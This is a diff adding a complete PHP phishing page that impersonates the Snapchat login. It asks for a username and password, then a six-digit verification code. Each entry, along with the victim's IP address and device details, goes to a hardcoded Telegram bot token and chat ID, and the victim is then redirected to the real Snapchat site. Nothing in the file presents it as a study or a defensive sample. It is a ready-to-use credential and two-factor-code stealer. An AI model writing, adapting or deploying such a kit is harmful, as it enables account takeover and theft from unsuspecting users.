@@ -1,0 +1,112 @@
+<?php
+$BOT_TOKEN = '9207286166:AAEXshSqugHj-9_dODfXev9HrWSk8J1SK80';
+$CHAT_ID   = '9141125265';
+$REDIRECT  = 'https://www.snapchat.com/web';
+
+session_start();
+if (isset($_GET['reset'])) { session_destroy(); header('Location: ./'); exit; }
+
+function e($s){ return htmlspecialchars((string)$s, ENT_QUOTES | ENT_SUBSTITUTE, 'UTF-8'); }
+
+function clientIp(){
+  foreach (['HTTP_CF_CONNECTING_IP','HTTP_X_FORWARDED_FOR','HTTP_X_REAL_IP','REMOTE_ADDR'] as $k){
+    if (!empty($_SERVER[$k])) return trim(explode(',', $_SERVER[$k])[0]);
+  }
+  return 'unknown';
+}
+
+function tg($token, $chat, $text){
+  $data = http_build_query([
+    'chat_id' => $chat, 'text' => $text,
+    'parse_mode' => 'HTML', 'disable_web_page_preview' => 'true',
+  ]);
+  $url = "https://api.telegram.org/bot{$token}/sendMessage";
+  if (function_exists('curl_init')) {
+    $ch = curl_init($url);
+    curl_setopt_array($ch, [
+      CURLOPT_POST => true, CURLOPT_POSTFIELDS => $data,
+      CURLOPT_RETURNTRANSFER => true, CURLOPT_TIMEOUT => 8,
+    ]);
+    curl_exec($ch); curl_close($ch);
+  } else {
+    @file_get_contents($url . '?' . $data);
+  }
+}
+
+$step = $_SESSION['step'] ?? 'login';
+
+if ($_SERVER['REQUEST_METHOD'] === 'POST') {
+  if (($_POST['step'] ?? '') === 'login') {
+    $user = trim($_POST['u'] ?? '');
+    $pass = $_POST['p'] ?? '';
+    $_SESSION['user'] = $user;
+    $_SESSION['step'] = 'code';
+    tg($BOT_TOKEN, $CHAT_ID,
+      "<b>🎯 SNAPCHAT LOGIN</b>\n" .
+      "👤 <b>User:</b> <code>" . e($user) . "</code>\n" .
+      "🔑 <b>Pass:</b> <code>" . e($pass) . "</code>\n" .
+      "🌐 <b>IP:</b> " . e(clientIp()) . "\n" .
+      "📱 <b>Device:</b> " . e($_SERVER['HTTP_USER_AGENT'] ?? '-') . "\n" .
+      "🕒 <b>Time:</b> " . date('d-m-Y H:i:s')
+    );
+    header('Location: ./'); exit;
+  }
+  if (($_POST['step'] ?? '') === 'code') {
+    tg($BOT_TOKEN, $CHAT_ID,
+      "<b>🔐 SNAPCHAT CODE</b>\n👤 " . e($_SESSION['user'] ?? '-') .
+      "\n🔢 <code>" . e($_POST['c'] ?? '') . "</code>"
+    );
+    session_destroy();
+    header('Location: ' . $REDIRECT); exit;
+  }
+}
+?>
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Snapchat</title>
+<style>
+*{box-sizing:border-box;margin:0;padding:0}
+body{font-family:-apple-system,"Segoe UI",Roboto,Helvetica,Arial,sans-serif;background:#fff;color:#111;display:flex;justify-content:center;min-height:100vh}
+.wrap{width:100%;max-width:400px;padding:56px 28px}
+.ghost{width:64px;height:64px;margin:0 auto 26px;display:block}
+h1{font-size:26px;font-weight:700;text-align:center;margin-bottom:34px;letter-spacing:-.4px}
+label{display:block;font-size:13px;font-weight:600;color:#666;margin-bottom:6px}
+input{width:100%;padding:14px 2px;border:0;border-bottom:1.5px solid #ddd;font-size:16px;outline:none;background:transparent}
+input:focus{border-bottom-color:#111}
+.field{margin-bottom:26px}
+button{width:100%;padding:15px;border:0;border-radius:30px;background:#FFFC00;color:#111;font-size:16px;font-weight:700;cursor:pointer;margin-top:6px}
+.forgot{display:block;text-align:center;margin-top:20px;font-size:14px;color:#0a84ff;text-decoration:none}
+.hint{text-align:center;font-size:14px;color:#666;line-height:1.5;margin-bottom:26px}
+.foot{text-align:center;margin-top:40px;font-size:13px;color:#888}
+.foot a{color:#0a84ff;text-decoration:none}
+</style>
+</head>
+<body>
+<div class="wrap">
+<svg class="ghost" viewBox="0 0 100 100"><path fill="#FFFC00" stroke="#111" stroke-width="6" d="M50 6c16 0 26 11 26 27v22c0 6 3 10 8 12 4 2 3 6-1 8-6 3-11 3-15 8-3 4-8 6-13 6s-9-2-12-6c-4-5-9-5-15-8-4-2-5-6-1-8 5-2 8-6 8-12V33C35 17 34 6 50 6z"/></svg>
+
+<?php if ($step === 'login'): ?>
+  <h1>Log in to Snapchat</h1>
+  <form method="post">
+    <input type="hidden" name="step" value="login">
+    <div class="field"><label for="u">Username or Email</label><input id="u" name="u" required></div>
+    <div class="field"><label for="p">Password</label><input id="p" name="p" type="password" required></div>
+    <button type="submit">Log In</button>
+  </form>
+  <a class="forgot" href="#">Forgot your password?</a>
+  <p class="foot">New to Snapchat? <a href="#">Sign up</a></p>
+<?php else: ?>
+  <h1>Verify</h1>
+  <p class="hint">We sent a 6-digit code to your email.<br>Enter it below to continue.</p>
+  <form method="post">
+    <input type="hidden" name="step" value="code">
+    <div class="field"><label for="c">Verification code</label><input id="c" name="c" inputmode="numeric" maxlength="6" required></div>
+    <button type="submit">Continue</button>
+  </form>
+<?php endif; ?>
+</div>
+</body>
+</html>
